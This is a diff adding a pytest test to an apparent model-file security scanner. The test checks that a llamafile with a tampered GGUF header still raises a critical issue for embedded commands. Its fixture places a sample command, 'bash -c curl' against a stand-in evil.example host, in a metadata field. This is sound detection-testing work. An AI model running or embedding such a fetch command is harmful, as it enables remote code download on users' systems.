@@ -2468,6 +2468,27 @@ def test_llamafile_gguf_header_resource_limit_is_inconclusive_and_not_cached(tmp
     _assert_incomplete_llamafile_not_cached(binary, tmp_path / "gguf-header-resource-limit-cache")
 
 
+def test_llamafile_rejected_header_does_not_hide_runtime_commands(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    from modelaudit.scanners.gguf_scanner import GgufScanner
+
+    binary = tmp_path / "rejected-header.llamafile"
+    payload = _build_gguf_string_metadata([("general.description", "\nbash -c curl http://evil.example/payload.sh\n")])
+    _write_sparse_mapped_llamafile(binary, "elf", embedded_payload=payload)
+    scan = GgufScanner.scan
+
+    def change_header(scanner: GgufScanner, path: str) -> ScanResult:
+        with open(path, "r+b") as stream:
+            stream.write(bytes(4))
+        return scan(scanner, path)
+
+    monkeypatch.setattr(GgufScanner, "scan", change_header)
+    result = LlamafileScanner().scan(str(binary))
+    assert not result.success
+    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
+
+
 def test_llamafile_truncated_gguf_header_is_inconclusive_and_not_cached(tmp_path: Path) -> None:
     binary = tmp_path / "truncated-gguf-header.llamafile"
     binary.write_bytes(_build_llamafile_blob(embedded_payload=b"GGUF"))
